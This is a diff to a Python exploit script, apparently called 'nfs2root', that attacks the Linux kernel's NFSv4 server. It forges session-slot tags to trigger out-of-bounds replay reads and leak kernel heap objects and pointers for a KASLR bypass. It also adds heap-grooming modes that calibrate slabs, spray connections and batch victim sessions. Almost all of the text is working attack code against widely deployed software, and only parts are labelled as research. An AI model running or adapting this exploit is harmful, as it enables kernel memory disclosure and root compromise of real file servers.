@@ -39,11 +39,18 @@ def opaque(b): return p32(len(b)) + b + b"\x00" * pad4(len(b))
 def u32(b, o): return struct.unpack_from(">I", b, o)[0]
 
 
+CRED = [None]   # optional (uid, [gids], machine-name) override for AUTH_UNIX
+
 def rpc(xid, body, flavor):
     if flavor == AUTH_NULL:
         cred = p32(AUTH_NULL) + p32(0)
     else:
-        cb = p32(0) + opaque(b"x") + p32(0) + p32(0) + p32(0)
+        if CRED[0] is not None:
+            uid, gids, name = CRED[0]
+            gh = b"".join(p32(g) for g in gids)
+            cb = p32(0) + opaque(name) + p32(uid) + p32(0) + p32(len(gids)) + gh
+        else:
+            cb = p32(0) + opaque(b"x") + p32(0) + p32(0) + p32(0)
         cred = p32(AUTH_UNIX) + p32(len(cb)) + cb
     return (p32(xid) + p32(0) + p32(2) + p32(100003) + p32(4) + p32(1)
             + cred + p32(0) + p32(0) + body)
@@ -99,7 +106,16 @@ class NFS:
         if len(data) < 24 or data[4:8] != p32(1) or data[8:12] != p32(0):
             return None
         off = 20 + ((struct.unpack(">I", data[16:20])[0] + 3) // 4) * 4
-        if off + 4 > len(data) or u32(data, off) != 0: return None
+        if off + 4 > len(data):
+            if os.environ.get("NFS2ROOT_DEBUG") == "1":
+                print("[dbg] recv short body off=%d len=%d" % (off, len(data)),
+                      flush=True)
+            return None
+        if u32(data, off) != 0:
+            if os.environ.get("NFS2ROOT_DEBUG") == "1":
+                print("[dbg] recv nfs status=%d len=%d"
+                      % (u32(data, off), len(data)), flush=True)
+            return None
         return data[off + 4:]
 
 
@@ -148,17 +164,32 @@ def short_tag(group_info):
     return bytes(t)
 
 
-def leak_once(nf, sid, j0, seq1, seq2):
+SEEN = set()      # (sessionid, slotid) already leaked; keeps a j0 sweep moving
+
+
+def leak_once(nf, sid, j0, seq1, seq2, debug=False):
     nf.call(compound(corrupt_tag(DATALEN), [sequence(sid, seq1, 1, j0)]))
     r2 = nf.call(compound(short_tag(GROUP_INFO), [sequence(sid, seq2, 1, j0)]))
     st2 = walk(r2)[0]
     if st2 is None: return None
-    sc = ((st2 >> 16) & 0xFF) | (((st2 >> 8) & 0xFF) << 8) | ((st2 & 0xFF) << 16) \
-         | (((len(short_tag(GROUP_INFO)) >> 24) & 0xFF) << 24)
+    _sc = os.environ.get("NFS2ROOT_SCANSEQ")
+    if _sc is not None:
+        sc = int(_sc, 0)
+    else:
+        # Legacy heuristic: the truncated second reply's status bytes encode
+        # the seqid the corrupted neighbour carries.
+        sc = ((st2 >> 16) & 0xFF) | (((st2 >> 8) & 0xFF) << 8) | ((st2 & 0xFF) << 16) \
+             | (((len(short_tag(GROUP_INFO)) >> 24) & 0xFF) << 24)
+    if debug:
+        print("[dbg] j0=%d st2=%#x sc=%#x" % (j0, st2, sc), flush=True)
     for j in range(NSLOTS):
-        if j == j0: continue
+        if j == j0 or (sid, j) in SEEN: continue
         rr = nf.call(compound(b"", [sequence(sid, sc, 1, j)]))
         if rr and len(rr) >= DATALEN + 8:
+            if debug:
+                print("[dbg] j0=%d corrupted slot=%d blob=%d st2=%#x sc=%#x"
+                      % (j0, j, len(rr), st2, sc), flush=True)
+            SEEN.add((sid, j))
             return sc, rr[-DATALEN:]
     return None
 
@@ -214,8 +245,19 @@ def vote_slide(blob):
 def main():
     if len(sys.argv) < 2:
         print(__doc__.strip()); return 2
+    try:
+        import resource
+        resource.setrlimit(resource.RLIMIT_NOFILE, (65535, 65535))
+    except Exception:
+        pass
+    global DATALEN
     host = sys.argv[1]
     port = int(sys.argv[2]) if len(sys.argv) > 2 else 2049
+    # The forged sl_datalen decides how far past the slot array the replay
+    # reads.  The 84-slot array is one order-1 block (8192 bytes); the default
+    # 3840 never crosses it, so it can only ever show other nfsd4_slot records.
+    # Raise it to reach the following physical pages (kmalloc-64 conn slabs).
+    DATALEN = int(os.environ.get("NFS2ROOT_DATALEN", str(DATALEN)), 0)
     nf = NFS(host, port)
     call = nf.call
 
@@ -266,34 +308,441 @@ def main():
 
     print("[*] client %016x carrier %s" % (clid, carrier.hex()), flush=True)
 
+    # ---- calibration mode (research): drive kmalloc-96 and kmalloc-64 to an
+    # exact slab boundary using /sys/kernel/slab/*/slabs, then create the
+    # victim as a *solo* CREATE_SESSION so its conn allocation is the very next
+    # kmalloc-64 allocation: it starts a fresh conn page right after the
+    # victim's two slot pages.  Run with a single vCPU and one nfsd thread.
+    # ---- kmalloc-192 session leak: choose maxresp_cached=192 so slot_bytes =
+    # (192-80)+72 = 184 and a 2-slot session struct is 176+16 = 192: slots and
+    # nfsd4_session share kmalloc-192.  The OOB slot then leaks session objects;
+    # se_sessionid (+56) identifies them and se_conns.next (+152) is a conn
+    # address (cn_persession is at conn+0).  Tag layout for slotsize 184:
+    # tag[i] lands at neighbour+(i-81), tag_len = maxresp_cached-36 = 156.
+    leak192 = int(os.environ.get("NFS2ROOT_LEAK192", "0"))
+    if leak192:
+        S192, TAG192 = 160, 124
+
+        def tag192(datalen, seqid, group_info):
+            t = bytearray(TAG192)
+            struct.pack_into("<I", t, 49, seqid & 0xFFFFFFFF)   # sl_seqid
+            struct.pack_into("<I", t, 53, 0)                    # sl_status
+            struct.pack_into("<I", t, 57, 0xFFFFFFFF)           # cr_uid
+            struct.pack_into("<I", t, 61, 0xFFFFFFFF)           # cr_gid
+            struct.pack_into("<Q", t, 65, group_info)           # cr_group_info
+            struct.pack_into("<I", t, 113, datalen)             # sl_datalen
+            struct.pack_into("<H", t, 117, 1)                   # sl_opcnt
+            t[119] = 0x02 | 0x04 | 0x08                         # sl_flags
+            return bytes(t)
+
+        sids = []
+        for _ in range(leak192):
+            r = call(compound(b"", [create_session(clid, nextcs(), S192, 2)]))
+            st, o = walk(r)
+            if not o or o[0][1]:
+                print("[!] leak192 create failed (%s)" % st, flush=True)
+                break
+            sids.append(r[o[0][2]:o[0][2] + 16])
+            if len(sids) == 1:
+                print("[dbg] granted maxresp_cached=%d maxreqs=%d"
+                      % (u32(r, o[0][2] + 36), u32(r, o[0][2] + 44)),
+                      flush=True)
+        print("[*] leak192: %d sessions (cached=%d, maxreqs=2, slotsize=152)"
+              % (len(sids), S192), flush=True)
+        known = set(sids)
+        dump = os.environ.get("NFS2ROOT_DUMP")
+        # trigger a few sessions per round, then scan all our slots once
+        for rnd in range(0, min(len(sids), 32), 4):
+            sq = 0x5a5a0000 + rnd
+            for at in range(rnd, rnd + 4):
+                if at >= len(sids): break
+                sid = sids[at]
+                for s in (0, 1):
+                    rp = call(compound(b"", [sequence(sid, 1, 1, s)]), AUTH_UNIX)
+                    if rnd == 0 and at == 0:
+                        print("[dbg] prime slot%d len=%s walk=%s"
+                              % (s, len(rp) if rp else None, walk(rp)), flush=True)
+                tr = call(compound(tag192(DATALEN, sq, GROUP_INFO),
+                                   [sequence(sid, 2, 1, 0)]))
+                if rnd == 0 and at == 0:
+                    print("[dbg] trigger reply len=%s walk=%s"
+                          % (len(tr) if tr else None, walk(tr)), flush=True)
+                    rr2 = call(compound(b"", [sequence(sid, 2, 1, 0)]))
+                    print("[dbg] self-replay len=%s walk=%s"
+                          % (len(rr2) if rr2 else None, walk(rr2)), flush=True)
+                    if rr2:
+                        pat = struct.pack("<I", sq)
+                        oo = rr2.find(pat)
+                        print("[dbg] sq@%s tail=%s" % (oo, rr2[-64:].hex()),
+                              flush=True)
+            blob = None
+            for sid_i in sids:
+                for s in (0, 1):
+                    rr = call(compound(b"", [sequence(sid_i, sq, 1, s)]))
+                    if rr and len(rr) >= DATALEN + 8:
+                        blob = rr[-DATALEN:]; break
+                if blob: break
+            if not blob:
+                print("[dbg] leak192 round %d: no blob" % rnd, flush=True)
+                continue
+            if dump:
+                with open("%s.l192.r%02d" % (dump, rnd), "wb") as fh:
+                    fh.write(blob)
+            hits = []
+            for o in range(0, len(blob) - 16 + 1):
+                if blob[o:o + 16] in known:
+                    conn = struct.unpack_from("<Q", blob, o + 96)[0]
+                    sl0 = struct.unpack_from("<Q", blob, o + 120)[0]
+                    hits.append((o, blob[o:o + 16], conn, sl0))
+            print("[dbg] leak192 round %d: blob=%d sessionid_hits=%d"
+                  % (rnd, len(blob), len(hits)), flush=True)
+            for o, sidv, conn, sl0 in hits[:6]:
+                print("[+] sid@%#x %s se_conns.next=%#x se_slots[0]=%#x"
+                      % (o, sidv.hex(), conn, sl0), flush=True)
+            if hits:
+                return 0
+        print("[!] leak192: no session object in %d triggers" % min(len(sids), 32),
+              flush=True)
+        return 3
+
+    if os.environ.get("NFS2ROOT_CALIBRATE") == "1":
+        def objs_per(name):
+            with open("/sys/kernel/slab/%s/objs_per_slab" % name) as fh:
+                return int(fh.read().split()[0])
+
+        OPS = objs_per("kmalloc-96")   # 42 for slot_bytes=92, order 0
+        OP64 = objs_per("kmalloc-64")  # 64, order 0
+
+        def slabs(name):
+            try:
+                with open("/sys/kernel/slab/%s/slabs" % name) as fh:
+                    return int(fh.read().split()[0])
+            except Exception as e:
+                print("[!] cannot read %s slabs: %r" % (name, e), flush=True)
+                return -1
+
+        def calib_session():
+            r = call(compound(b"", [create_session(clid, nextcs(), CACHED, 1)]))
+            st, o = walk(r)
+            if not o or o[0][1]:
+                print("[!] calibration CREATE_SESSION failed (%s)" % st, flush=True)
+                return False
+            return True
+
+        # 0) Drain the kmalloc-64 free pool (left by closed connections and
+        # expired clients) with live conn-only transports, so the victim loop
+        # reaches a slab boundary quickly.  Safe with 1 vCPU even with many
+        # nfsd threads: all allocations stay on CPU0.
+        drain = int(os.environ.get("NFS2ROOT_DRAIN", "0"))
+        drain_socks = []
+        for _ in range(drain):
+            try:
+                s = NFS(host, port)
+                r = s.call(compound(b"", [sequence(carrier, nextseq(), 0, 0)]))
+                st, o = walk(r)
+                if not (st == 0 and o and not o[0][1]):
+                    print("[!] drain conn failed (%s)" % st, flush=True)
+                    s.close(); break
+                drain_socks.append(s)
+            except Exception as e:
+                print("[!] drain stopped: %r" % (e,), flush=True); break
+        if drain:
+            print("[*] calibration: drained %d live conns" % len(drain_socks),
+                  flush=True)
+
+        # 1) kmalloc-96: find the next fresh page, then fill it exactly.
+        prev = slabs("kmalloc-96")
+        if prev < 0: return 1
+        found = False
+        for _ in range(OPS * 4):
+            if not calib_session(): return 1
+            cur = slabs("kmalloc-96")
+            if cur > prev:
+                found = True
+                break
+            prev = cur
+        if not found:
+            print("[!] kmalloc-96: no new slab observed", flush=True); return 1
+        for _ in range(OPS - 1):
+            if not calib_session(): return 1
+        s96_full = slabs("kmalloc-96")
+        print("[*] calibration: kmalloc-96 page full (objs_per_slab=%d, slabs=%d)"
+              % (OPS, s96_full), flush=True)
+
+        # 3) victim loop: each solo 84-slot session starts and ends exactly on a
+        # kmalloc-96 page boundary (84 = 2 * objs_per_slab), so its two slot
+        # pages are fresh and full.  The victim whose conn allocation hits a
+        # kmalloc-64 slab boundary (d64 == 1) gets a fresh conn page right
+        # after its second slot page; test the leak on that one.
+        tested = 0
+        for k in range(260):
+            b96, b64 = slabs("kmalloc-96"), slabs("kmalloc-64")
+            r = call(compound(b"", [create_session(clid, nextcs(), CACHED, NSLOTS)]))
+            st, o = walk(r)
+            if not o or o[0][1]:
+                print("[!] victim CREATE_SESSION failed (%s)" % st, flush=True)
+                return 1
+            vsid = r[o[0][2]:o[0][2] + 16]
+            vmax = u32(r, o[0][2] + 44)
+            a96, a64 = slabs("kmalloc-96"), slabs("kmalloc-64")
+            d96, d64 = a96 - b96, a64 - b64
+            print("[dbg] victim #%d %s maxreqs=%d d96=%d d64=%d"
+                  % (k, vsid.hex(), vmax, d96, d64), flush=True)
+            if vmax != NSLOTS:
+                print("[!] victim maxreqs=%d (DRC memory?); abort" % vmax, flush=True)
+                return 4
+            if d64 != 1:
+                continue
+            tested += 1
+            # Prime every slot so the blob shows real slot records and the page
+            # boundary is visible.  AUTH_UNIX with 0 gids -> groups_alloc(0) is
+            # kmalloc-8, so this does not perturb the kmalloc-64 conn page.
+            for i in range(NSLOTS):
+                call(compound(b"", [sequence(vsid, 1, 1, i)]), AUTH_UNIX)
+            for j0 in range(4, NSLOTS, 4):
+                call(compound(b"", [sequence(vsid, 1, 1, j0)]), AUTH_UNIX)
+                got = leak_once(nf, vsid, j0, 2, 3, True)
+                if not got:
+                    continue
+                _sc, b0 = got
+                cs = scan_conns(b0); sl = vote_slide(b0)
+                print("[dbg] calib victim #%d j0=%d blob=%d conns=%d slide=%s"
+                      % (k, j0, len(b0), len(cs),
+                         hex(sl) if sl else None), flush=True)
+                dump = os.environ.get("NFS2ROOT_DUMP")
+                if dump:
+                    with open("%s.cal.v%03d.j%02d" % (dump, k, j0), "wb") as fh:
+                        fh.write(b0)
+                if cs:
+                    base = vote_conn_base(cs)
+                    print("[+] CONN PAGE: victim #%d sid=%s j0=%d base=%s"
+                          % (k, vsid.hex(), j0, hex(base) if base else None),
+                          flush=True)
+                    return 0
+        print("[!] calibration: %d aligned victim(s), no conn page leaked"
+              % tested, flush=True)
+        return 3
+
+    # ---- experimental: batch of victim sessions with no extra allocations
+    # between a session's 84 slots and its own conn.  The session whose conn
+    # allocation lands on a kmalloc-64 slab boundary starts a fresh conn page
+    # right after its slot pages; leak_once() then finds it.
+    batch = int(os.environ.get("NFS2ROOT_BATCH", "0"))
+    if batch:
+        sids = []
+        for i in range(0, batch, 14):
+            n = min(14, batch - i)
+            ops = [sequence(carrier, nextseq(), 0, 0)]
+            ops += [create_session(clid, nextcs(), CACHED, NSLOTS) for _ in range(n)]
+            r = call(compound(b"", ops)); st, o = walk(r)
+            got = [r[x[2]:x[2] + 16] for x in o
+                   if x[0] == OP_CREATE_SESSION and not x[1]]
+            if len(got) != n:
+                print("[!] batch create %d/%d (%s)" % (len(got), n, st), flush=True)
+                break
+            sids += got
+        print("[*] batch: %d sessions x %d slots" % (len(sids), NSLOTS), flush=True)
+        _dbg = os.environ.get("NFS2ROOT_DEBUG") == "1"
+        if "NFS2ROOT_J0" in os.environ:
+            j0s = tuple(int(x, 0) for x in os.environ["NFS2ROOT_J0"].split(",") if x)
+        else:
+            j0s = (45, 52, 59, 66, 73, 80)
+        for idx, sid in enumerate(sids):
+            for j0 in j0s:
+                call(compound(b"", [sequence(sid, 1, 1, j0)]), AUTH_UNIX)
+                got = leak_once(nf, sid, j0, 2, 3, _dbg)
+                if not got:
+                    continue
+                _sc, b0 = got
+                cs = scan_conns(b0); sl = vote_slide(b0)
+                print("[dbg] batch %d j0=%d blob=%d conns=%d slide=%s"
+                      % (idx, j0, len(b0), len(cs),
+                         hex(sl) if sl else None), flush=True)
+                dump = os.environ.get("NFS2ROOT_DUMP")
+                if dump:
+                    with open("%s.b%03d.j%02d" % (dump, idx, j0), "wb") as fh:
+                        fh.write(b0)
+                if cs:
+                    base = vote_conn_base(cs)
+                    print("[+] conn page: session #%d j0=%d base=%s"
+                          % (idx, j0, hex(base) if base else None), flush=True)
+                    return 0
+        print("[!] batch: no conn page in %d sessions" % len(sids), flush=True)
+        return 3
+
+
     # ---- leak loop: slide + conn run
     slide = None; pos_sids = []; found = None; j0_hit = None
     attempts = int(os.environ.get("NFS2ROOT_ATTEMPTS", "24"))
+    debug = os.environ.get("NFS2ROOT_DEBUG") == "1"
+    victim_first = os.environ.get("NFS2ROOT_VICTIM_FIRST") == "1"
+    conns_after = int(os.environ.get("NFS2ROOT_CONNS_AFTER", "0"))
+    j0_list = tuple(int(x, 0) for x in os.environ.get("NFS2ROOT_J0", "41,42").split(",") if x)
+    scan_mode = os.environ.get("NFS2ROOT_SCAN") == "1"
+    rotate = os.environ.get("NFS2ROOT_J0_ROTATE") == "1"
+    warm_conns = int(os.environ.get("NFS2ROOT_WARM_CONNS", "0"))
+    keep_socks = []
     for at in range(attempts):
-        ops = [sequence(carrier, nextseq(), 0, 0)]
-        sids = []
-        for _ in range(14):
-            ops.append(create_session(clid, nextcs(), CACHED, 0))
-        ops.append(create_session(clid, nextcs(), CACHED, NSLOTS))
-        r = call(compound(b"", ops))
-        st, o = walk(r)
-        new = [r[x[2]:x[2] + 16] for x in o if x[0] == OP_CREATE_SESSION and not x[1]]
-        if len(new) != 15:
-            print("[!] attempt %d: %d sessions (%s)" % (at, len(new), st), flush=True)
-            break
-        pos_sids += new
-        victim = new[-1]
+        # Saturate kmalloc-64 with conn-only allocations *before* the victim,
+        # so the first fresh conn slab allocated after the victim's slot pages
+        # is a brand-new page (and, with sequential buddy allocation, the page
+        # that follows the victim slab).
+        if warm_conns:
+            ok = 0
+            for _ in range(warm_conns):
+                try:
+                    s = NFS(host, port)
+                    r = s.call(compound(b"", [sequence(carrier, nextseq(), 0, 0)]))
+                    st, ops = walk(r)
+                    if st == 0 and ops and not ops[0][1]:
+                        ok += 1
+                    keep_socks.append(s)
+                except Exception:
+                    break
+            if debug:
+                print("[dbg] warm conns: %d/%d ok" % (ok, warm_conns), flush=True)
+        # Session spec order is allocation order.  Each session needs at least
+        # one slot, so conn-only spray is done through extra TCP connections.
+        specs = []
+        if victim_first:
+            specs.append(NSLOTS)
+        specs += [0] * 14
+        if not victim_first:
+            specs.append(NSLOTS)
+        specs += [0] * conns_after
+        new = []
+        if not victim_first and conns_after == 0:
+            # Original allocation order: one COMPOUND, 14 filler sessions
+            # then the victim (keeps the reference heap layout unchanged).
+            ops = [sequence(carrier, nextseq(), 0, 0)]
+            ops += [create_session(clid, nextcs(), CACHED, sl) for sl in specs]
+            r = call(compound(b"", ops))
+            st, o = walk(r)
+            got = [(r[x[2]:x[2] + 16], u32(r, x[2] + 44))
+                   for x in o if x[0] == OP_CREATE_SESSION and not x[1]]
+            if len(got) != len(specs):
+                print("[!] attempt %d: %d/%d sessions (%s)"
+                      % (at, len(got), len(specs), st), flush=True)
+                continue
+            new = got
+        else:
+            for i in range(0, len(specs), 14):
+                chunk = specs[i:i + 14]
+                ops = [sequence(carrier, nextseq(), 0, 0)]
+                ops += [create_session(clid, nextcs(), CACHED, sl) for sl in chunk]
+                r = call(compound(b"", ops))
+                st, o = walk(r)
+                got = [(r[x[2]:x[2] + 16], u32(r, x[2] + 44))
+                       for x in o if x[0] == OP_CREATE_SESSION and not x[1]]
+                if len(got) != len(chunk):
+                    print("[!] attempt %d: %d/%d sessions (%s)"
+                          % (at, len(got), len(chunk), st), flush=True)
+                    break
+                new += got
+        if len(new) != len(specs):
+            continue
+        pos_sids += [s for s, _ in new]
+        victim = new[0][0] if victim_first else new[14][0]
+        # Prime every slot we own with seqid 1 so the later scan can select the
+        # replay (DRC) branch with a *known* seqid.  The victim is primed by the
+        # AUTH_UNIX loop below, which also installs its real svc_cred.
+        vi = 0 if victim_first else 14
+        if os.environ.get("NFS2ROOT_PRIME_ALL") == "1":
+            for k, (sid_i, mx) in enumerate(new):
+                if k == vi: continue
+                for s in range(max(1, mx)):
+                    call(compound(b"", [sequence(sid_i, 1, 1, s)]), AUTH_UNIX)
         # give every slot a real AUTH_UNIX svc_cred: copy_cred() stores it in
         # the slot, and the OOB window then leaks its group_info/principal.
+        distinct = os.environ.get("NFS2ROOT_DISTINCT_CREDS") == "1"
         for i in range(NSLOTS):
+            if distinct:
+                # 8 + 14*4 = 64 bytes -> kmalloc-64, same cache as nfsd4_conn
+                CRED[0] = (1000 + i, [100 + 14 * i + k for k in range(14)],
+                           ("c%03d" % i).encode())
             call(compound(b"", [sequence(victim, 1, 1, i)]), AUTH_UNIX)
-        got = None
-        for j0 in (41, 42):
-            got = leak_once(nf, victim, j0, 2, 3)
-            if got: break
-        if not got:
+        CRED[0] = None
+        # Conn-only spray: open fresh TCP connections that reference the
+        # carrier session.  Each one allocates exactly one nfsd4_conn in
+        # kmalloc-64 (its own singleton xpt_users list) without allocating any
+        # new nfsd4_slot, so the fresh kmalloc-64 slab pages land right after
+        # the victim's kmalloc-96 slab.  Kept open: closing one is the trigger.
+        conn_spray = int(os.environ.get("NFS2ROOT_CONN_SPRAY", "0"))
+        spray_socks = []
+        spray_ok = 0
+        for _ in range(conn_spray):
+            try:
+                s = NFS(host, port)
+                r = s.call(compound(b"", [sequence(carrier, nextseq(), 0, 0)]))
+                st, ops = walk(r)
+                if st == 0 and ops and not ops[0][1]:
+                    spray_ok += 1
+                elif debug and spray_ok == 0:
+                    print("[dbg] spray seq failed: st=%s ops=%s" % (st, ops),
+                          flush=True)
+                spray_socks.append(s)
+            except Exception as e:
+                if debug:
+                    print("[dbg] spray connect failed: %r" % (e,), flush=True)
+                break
+        if conn_spray and debug:
+            print("[dbg] conn spray: %d/%d sockets, %d SEQUENCE ok"
+                  % (len(spray_socks), conn_spray, spray_ok), flush=True)
+        j0_all = os.environ.get("NFS2ROOT_J0_ALL") == "1"
+        hit = None
+        j0s = ((at * 5 + 3) % (NSLOTS - 1),) if rotate else j0_list
+        for j0 in j0s:
+            got = leak_once(nf, victim, j0, 2, 3, debug)
+            if not got:
+                continue
+            if j0_all:
+                sc0, b0 = got
+                cs0 = scan_conns(b0)
+                sl0 = vote_slide(b0)
+                print("[dbg] sweep j0=%d blob=%d conns=%d slide=%s"
+                      % (j0, len(b0), len(cs0),
+                         hex(sl0) if sl0 else None), flush=True)
+                dump = os.environ.get("NFS2ROOT_DUMP")
+                if dump:
+                    with open("%s.j%02d" % (dump, j0), "wb") as fh:
+                        fh.write(b0)
+                # keep the first blob that actually reaches a conn slab
+                if cs0 and hit is None:
+                    hit = (sc0, b0, j0)
+                continue
+            hit = (got[0], got[1], j0)
+            break
+        if hit is None:
             continue
-        sc, blob = got
+        sc, blob, hit_j0 = hit
+        dump = os.environ.get("NFS2ROOT_DUMP")
+        if dump and not j0_all:
+            with open(dump, "wb") as fh:
+                fh.write(blob)
+            print("[dbg] blob dumped to %s" % dump, flush=True)
+        if debug or scan_mode:
+            _sl = vote_slide(blob)
+            _cs = scan_conns(blob)
+            nrec = 0
+            for k in range((len(blob) - 0x29) // 0x60):
+                if not (HLO <= struct.unpack_from("<Q", blob, 0x29 + k * 0x60)[0] < HHI):
+                    break
+                nrec = k + 1
+            npg = sum(1 for o in range(len(blob) - 8)
+                      if HLO <= struct.unpack_from("<Q", blob, o)[0] < HHI)
+            print("[dbg] at=%d j0=%s blob=%d slots=%d ptrs=%d nconns=%d slide=%s"
+                  % (at, hit_j0, len(blob), nrec, npg, len(_cs),
+                     hex(_sl) if _sl else None), flush=True)
+            if _cs:
+                for c in _cs[:8]:
+                    print("[dbg]   conn o=%#x xp=%#x se=%#x nx=%#x pr=%#x cb=%#x"
+                          % (c['o'], c['xp'], c['ses'], c['nx'], c['pr'],
+                             struct.unpack_from("<Q", blob, c['o'] + 0x28)[0]), flush=True)
+                if len(_cs) < 128:
+                    _b = vote_conn_base(_cs)
+                    print("[dbg]   base=%s" % (hex(_b) if _b else None), flush=True)
+        if scan_mode:
+            continue
         conns = scan_conns(blob)
         sl = vote_slide(blob)
         base = vote_conn_base(conns)
